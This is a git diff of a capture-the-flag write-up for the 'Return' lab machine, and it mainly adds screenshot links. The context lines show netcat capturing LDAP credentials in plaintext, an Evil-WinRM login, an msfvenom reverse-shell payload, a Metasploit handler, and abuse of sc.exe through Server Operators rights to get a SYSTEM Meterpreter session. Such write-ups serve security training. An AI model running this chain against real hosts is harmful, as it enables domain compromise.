@@ -110,6 +110,8 @@ Domain Sid: S-1-5-21-3750359090-2939318659-876128439
 [+] Host is part of a domain (not a workgroup)
 ```
 
+![enum4linux output](/images/writeups/return/enum4linux-1.png)
+
 This confirmed the domain, but it gave me no way in. I moved on to the website.
 
 ### The printer panel
@@ -151,6 +153,8 @@ Connection received on 10.129.102.16 60017
                        1edFg43012!!
 ```
 
+![netcat capturing LDAP credentials](/images/writeups/return/nc-4.png)
+
 The odd characters are the LDAP message around it. Netcat doesn't understand LDAP and prints everything as text, but the username and the password are easy to read: `return\svc-printer` with `1edFg43012!!`.
 
 ### Log in over WinRM
@@ -166,7 +170,11 @@ Info: Establishing connection to remote endpoint
 *Evil-WinRM* PS C:\Users\svc-printer\Documents>
 ```
 
+![Evil-WinRM shell established](/images/writeups/return/evilwinrm-5.png)
+
 `user.txt` is on the desktop of `svc-printer`.
+
+![User flag](/images/writeups/return/userflag-6.png)
 
 ---
 
@@ -209,6 +217,8 @@ Global Group memberships     *Domain Users
 The command completed successfully.
 ```
 
+![net user output showing Server Operators group](/images/writeups/return/show-net-user-7.png)
+
 Remote Management Users explains why WinRM let me in. **Server Operators** is the group that matters. It exists only on domain controllers, and its members can stop and start services there.
 
 ### Why a service leads to SYSTEM
@@ -231,6 +241,8 @@ Payload size: 354 bytes
 Final size of exe file: 73802 bytes
 ```
 
+![msfvenom generating payload](/images/writeups/return/msfvenom-8.png)
+
 Evil-WinRM can upload files itself, so I used the session I already had.
 
 ```powershell
@@ -245,6 +257,8 @@ Data: 98400 bytes of 98400 bytes copied
 Info: Upload successful!
 ```
 
+![shell uploaded](/images/writeups/return/shell-9.png)
+
 On my side, Metasploit waits for the connection:
 
 ```bash
@@ -256,6 +270,10 @@ set LPORT 4444
 run
 ```
 
+![Metasploit multi/handler configured](/images/writeups/return/multiculti-10.png)
+
+![The handler running and waiting on port 4444](/images/writeups/return/11.png)
+
 ### Point the service at my file
 
 ```powershell
@@ -265,6 +283,8 @@ sc.exe config vss binPath="C:\Users\svc-printer\Documents\shell-x86.exe"
 ```
 [SC] ChangeServiceConfig SUCCESS
 ```
+
+![sc.exe modifying service path](/images/writeups/return/sc.exec-12.png)
 
 The `.exe` in `sc.exe` is needed. In Windows PowerShell, `sc` on its own is short for `Set-Content`, which writes to a file and has nothing to do with services.
 
@@ -280,6 +300,8 @@ sc.exe start vss
 [*] Sending stage (177734 bytes) to 10.129.102.16
 [*] Meterpreter session 1 opened (10.10.14.242:4444 -> 10.129.102.16:52335) at 2025-10-04 17:43:46 +0000
 ```
+
+![Meterpreter session established](/images/writeups/return/meterpreter-13.png)
 
 ### Move out of the service before it dies
 
@@ -306,7 +328,13 @@ C:\Windows\system32>whoami
 nt authority\system
 ```
 
+![NT AUTHORITY\SYSTEM](/images/writeups/return/nt-auth-14.png)
+
 The migration is not what gave me SYSTEM. The service already ran with those rights. Moving only keeps the shell alive. `root.txt` is on the desktop of Administrator.
+
+![Root flag](/images/writeups/return/root.png)
+
+![Pwned](/images/writeups/return/pwned.png)
 
 ---
 
